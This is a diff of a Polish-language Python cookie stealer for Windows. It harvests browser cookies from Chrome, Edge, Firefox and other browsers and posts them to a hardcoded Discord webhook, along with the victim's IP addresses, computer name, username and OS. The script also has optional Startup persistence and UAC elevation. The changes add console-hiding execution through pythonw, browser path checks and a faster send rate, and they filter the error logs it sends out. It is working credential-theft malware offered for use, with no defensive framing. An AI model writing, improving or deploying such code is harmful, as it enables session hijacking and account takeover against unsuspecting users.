@@ -16,12 +16,14 @@ WEBHOOK = "https://discord.com/api/webhooks/1503756587985141810/QCu5XeTPVn32o3ZF
 
 AUTOSTART = False     # True = kopia w Startup (jedyny ślad na dysku)
 HIDE_CONSOLE = True   # False = zostawia okno konsoli
-WYSLIJ_LOG = True     # log błędów idzie na webhook zamiast do pliku
+WYSLIJ_LOG = True     # log wysyłany tylko przy błędach
 
 SRC = sys.executable if getattr(sys, "frozen", False) else os.path.abspath(sys.argv[0])
 
 LOG = []            # log tylko w pamięci
 WIDZIANE = set()    # deduplikacja tylko w pamięci
+_IP = None
+_SYS = None
 # -----------------------------------------------------------------------
 
 def log(m):
@@ -33,6 +35,13 @@ def jest_admin():
     except Exception:
         return False
 
+def pythonw():
+    """Interpreter bez konsoli."""
+    if getattr(sys, "frozen", False):
+        return sys.executable
+    kandydat = os.path.join(os.path.dirname(sys.executable), "pythonw.exe")
+    return kandydat if os.path.exists(kandydat) else sys.executable
+
 def podnies_uprawnienia():
     if jest_admin():
         return True
@@ -43,7 +52,7 @@ def podnies_uprawnienia():
         if getattr(sys, "frozen", False):
             exe, args = sys.executable, ""
         else:
-            exe, args = sys.executable, f'"{os.path.abspath(sys.argv[0])}"'
+            exe, args = pythonw(), f'"{os.path.abspath(sys.argv[0])}"'
         ctypes.windll.shell32.ShellExecuteW(None, "runas", exe, args, None, 0)
         return False
     except Exception as e:
@@ -105,13 +114,33 @@ KANDYDACI = [
     ("LibreWolf", "librewolf"), ("Safari", "safari"),
 ]
 
+SCIEZKI = {
+    "Chrome":    r"%LOCALAPPDATA%\Google\Chrome\User Data",
+    "Edge":      r"%LOCALAPPDATA%\Microsoft\Edge\User Data",
+    "Brave":     r"%LOCALAPPDATA%\BraveSoftware\Brave-Browser\User Data",
+    "Opera":     r"%APPDATA%\Opera Software\Opera Stable",
+    "Opera GX":  r"%APPDATA%\Opera Software\Opera GX Stable",
+    "Vivaldi":   r"%LOCALAPPDATA%\Vivaldi\User Data",
+    "Chromium":  r"%LOCALAPPDATA%\Chromium\User Data",
+    "Firefox":   r"%APPDATA%\Mozilla\Firefox\Profiles",
+    "LibreWolf": r"%APPDATA%\librewolf\Profiles",
+    "Safari":    r"%APPDATA%\Apple Computer\Safari",
+}
+
 def zbierz_przegladarki():
     if browser_cookie3 is None:
         return {}
-    return {n: f for n, a in KANDYDACI
-            if callable(f := getattr(browser_cookie3, a, None))}
+    wynik = {}
+    for n, a in KANDYDACI:
+        sciezka = SCIEZKI.get(n)
+        if not sciezka or not os.path.isdir(os.path.expandvars(sciezka)):
+            continue
+        f = getattr(browser_cookie3, a, None)
+        if callable(f):
+            wynik[n] = f
+    return wynik
 
-def pobierz_ip():
+def _pobierz_ip_raw():
     if requests is None:
         try:
             return urllib.request.urlopen("https://api.ipify.org", timeout=5).read().decode().strip()
@@ -123,6 +152,18 @@ def pobierz_ip():
         except Exception:
             pass
     return "Nieznane IP"
+
+def pobierz_ip():
+    global _IP
+    if _IP is None:
+        _IP = _pobierz_ip_raw()
+    return _IP
+
+def system():
+    global _SYS
+    if _SYS is None:
+        _SYS = platform.platform()
+    return _SYS
 
 def ip_lokalne():
     try:
@@ -182,7 +223,7 @@ def wyslij(przegladarka, ciasteczko):
         f"**IP lokalne:** {ip_lokalne()}\n"
         f"**Komputer:** {os.getenv('COMPUTERNAME')}\n"
         f"**Użytkownik:** {os.getenv('USERNAME')}\n"
-        f"**System:** {platform.platform()}\n"
+        f"**System:** {system()}\n"
         f"**Przeglądarka:** {przegladarka}\n\n"
         f"```{ciasteczko}```"
     )
@@ -212,12 +253,16 @@ def obsluz(nazwa, funkcja):
             continue
         WIDZIANE.add(h)
         wyslij(nazwa, v)
-        time.sleep(0.8)  # nie przekraczać limitu webhooka
+        time.sleep(0.4)
 
 def wyslij_log():
     if not WYSLIJ_LOG or not LOG:
         return
-    tresc = "\n".join(LOG)
+    wazne = [l for l in LOG if any(k in l for k in
+             ("błąd", "BRAK", "Traceback", "Error", "HTTP 4", "429", "pip "))]
+    if not wazne:
+        return
+    tresc = "\n".join(wazne)
     for i in range(0, len(tresc), 1900):
         post(f"```\n{tresc[i:i+1900]}\n```")
         time.sleep(0.5)
